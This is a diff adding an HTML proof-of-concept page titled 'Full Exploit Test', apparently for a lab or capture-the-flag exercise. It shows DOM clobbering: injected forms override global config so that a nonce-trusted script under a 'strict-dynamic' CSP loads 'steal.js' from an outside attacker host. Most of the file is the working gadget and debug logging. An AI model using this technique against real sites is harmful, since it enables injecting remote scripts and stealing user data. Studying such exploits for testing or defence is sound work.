@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Full Exploit Test</title>
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'nonce-test123' 'strict-dynamic'">
+</head>
+<body>
+    <!-- Simulating the injected div -->
+    <div id="injected">
+        <form id="renderConfig"><input name="mode" value="test"></form>
+        <form id="errorReporter"><input name="path" value="http://172.17.0.1:9999/steal.js"></form>
+    </div>
+
+    <!-- Simulating the template and card -->
+    <template id="rawMsg">test content</template>
+    <div id="card" data-mode="safe"></div>
+    <script id="errorReporterScript"></script>
+
+    <!-- Simulating the trusted scripts -->
+    <script nonce="test123">
+        // Simulating app.js behavior
+        (function () {
+            console.log("Starting app.js simulation...");
+
+            const n = document.getElementById("rawMsg");
+            const raw = n ? n.textContent : "";
+            const card = document.getElementById("card");
+
+            try {
+                const cfg = window.renderConfig || { mode: (card && card.dataset.mode) || "safe" };
+                console.log("cfg:", cfg);
+                console.log("cfg.mode:", cfg.mode);
+                const mode = cfg.mode.toLowerCase();
+                console.log("mode:", mode);
+            } catch (err) {
+                console.log("Caught error:", err.message);
+                window.lastRenderError = err ? String(err) : "unknown";
+                handleError();
+            }
+
+            function handleError() {
+                console.log("handleError called!");
+                const el = document.getElementById("errorReporterScript");
+                console.log("el:", el);
+                console.log("el.src:", el?.src);
+                if (el && el.src) {
+                    console.log("Already has src, returning");
+                    return;
+                }
+
+                const c = window.errorReporter || { path: "/telemetry/error-reporter.js" };
+                console.log("c:", c);
+                console.log("c.path:", c.path);
+                console.log("c.path.value:", c.path?.value);
+
+                const p = c.path && c.path.value
+                    ? c.path.value
+                    : String(c.path || "/telemetry/error-reporter.js");
+                console.log("p:", p);
+
+                const s = document.createElement("script");
+                s.id = "errorReporterScript";
+                let src = p;
+                try {
+                    src = new URL(p).href;
+                } catch (err) {
+                    src = p.startsWith("/") ? p : "/telemetry/" + p;
+                }
+                console.log("Final src:", src);
+                s.src = src;
+
+                if (el) {
+                    console.log("Replacing el with s");
+                    el.replaceWith(s);
+                } else {
+                    console.log("Appending s to head");
+                    document.head.appendChild(s);
+                }
+                console.log("Script element created and added!");
+            }
+        })();
+    </script>
+</body>
+</html>
